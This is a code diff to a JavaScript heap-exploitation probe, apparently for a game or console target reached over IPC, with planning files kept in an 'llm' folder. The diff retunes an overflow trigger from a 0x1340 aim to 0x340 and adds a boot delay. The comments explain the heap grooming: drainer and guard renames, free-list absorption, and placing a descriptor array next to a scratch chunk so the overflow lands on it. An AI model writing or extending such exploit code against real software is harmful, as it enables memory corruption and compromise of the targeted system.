@@ -4,8 +4,8 @@
  *
  * Phase 1 of llm/HEAP-SOLVER-PLAN.md. It runs the whole construction from
  * llm/HANDOFF-PLACEMENT.md, then the solver wave: release, commit, an ascending sweep of
- * drainer renames, two guard renames and the trigger, with the aim at the two-page distance
- * 0x1340. The sweep
+ * drainer renames, two guard renames and the trigger, with the aim at the short distance
+ * 0x340. The sweep
  * exists because the class-42 free list's f cannot be read over IPC: the wave absorbs it one
  * chunk at a time, from f = 0 up, and the readback is the verdict.
  * Every attempt uses the only aim that cannot cross the array for any run size.
@@ -621,6 +621,12 @@ const DOMAIN_HEADER = 0x10;
 const DOMAIN_BOX = 0x20;
 const DOMAIN_RESULT = 0x28;
 const DOMAIN_OBJECT = 0x30;
+/*
+ * The boot settle, before anything reads the heap: one second lets the game finish the work it
+ * already had in flight, so the early opens land on a quiet heap instead of racing it. Set to 0
+ * for a probe launched right after another one, where that work is already done.
+ */
+const START_DELAY_MS = 1000;
 
 export async function run() {
     /* The visual patch, the same line the main payload runs: one styled log surface on the
@@ -628,6 +634,11 @@ export async function run() {
      * frame so an awaited big-stage line paints before the pipeline continues. Production
      * clears the screen only in bench mode; this probe keeps the same default. */
     installLoaderLogPatch();
+
+    if (START_DELAY_MS > 0) {
+        await log("Start delay: " + START_DELAY_MS + " ms");
+        await waitMs(START_DELAY_MS);
+    }
 
     await log("==============================");
     await log("Solver probe: construction and one shot at the floor aim");
@@ -2897,18 +2908,16 @@ const RELEASE_LEAD_NS = 2000000n;
  * the array, not a copy length.
  */
 /*
- * The aim, and the length it forces on the path. The law is
- * d = k * 0x1000 + 0x600 * j - 0xCC0: the trigger's 0x301 scratch is the fifth chunk of its
- * class-42 page (0xCC0), and the descriptor array is chunk 0 (j = 0) of a class-51 slab whose
- * base sits k pages above the scratch's page base.
+ * The aim, and the length it forces on the path. It stays inside one page on purpose: the long
+ * path needs a descriptor past 0x1000, the transport refuses it (0xCE01 on all seven sends,
+ * measured 2026-12-10), and a longer copy would overwrite heap we do not own.
  *
- * k = 1 put the scratch's page at P, the page the chain fills with 128 cmd-400 objects, and a
- * page belongs to one class. The copy therefore landed in our own page, which is why the run of
- * 2026-12-10 came back with seven identical replies, a proven dose, and `readback=original`
- * with no neighbouring descriptor moved. The P fill adds one page between the two slabs, so the
- * new aim crosses two pages: 0x1340 = 0x2000 - 4 * 0x330, one of the two distances the late
- * chain measured on this build (0x2340 is the other one, k = 3). The normaliser still allocates
- * its fixed 0x301 scratch, so the class-42 geometry holds and only the overflow grows.
+ * The law is d = k * 0x1000 + 0x600 * j - c: the trigger's 0x301 scratch is one chunk of a
+ * class-42 page, and the descriptor array is chunk 0 (j = 0) of a class-51 slab whose base sits
+ * k pages above the scratch's page base. The guards hold four chunks -- each rename carries two
+ * 0x301 paths -- so the trigger's scratch is the fifth chunk, c = 4 * 0x330 = 0xCC0, and
+ * k = 1 gives d = 0x1000 - 0xCC0 = 0x340. That is the short path, the only one with no
+ * overwrite outside the two slabs.
  */
 /*
  * Six, the value the page-carving runs used: 0x1d20 (page + four chunks + transient) and
@@ -2917,7 +2926,7 @@ const RELEASE_LEAD_NS = 2000000n;
  * dose is known.
  */
 const SCRATCH_FILL = 6;
-const TRIGGER_AIM = 0x1340;
+const TRIGGER_AIM = 0x340;
 const TRIGGER_HEADER_BYTES = 0x12;
 const TRIGGER_PATH_BYTES = TRIGGER_AIM + TRIGGER_HEADER_BYTES + 1;
 /*
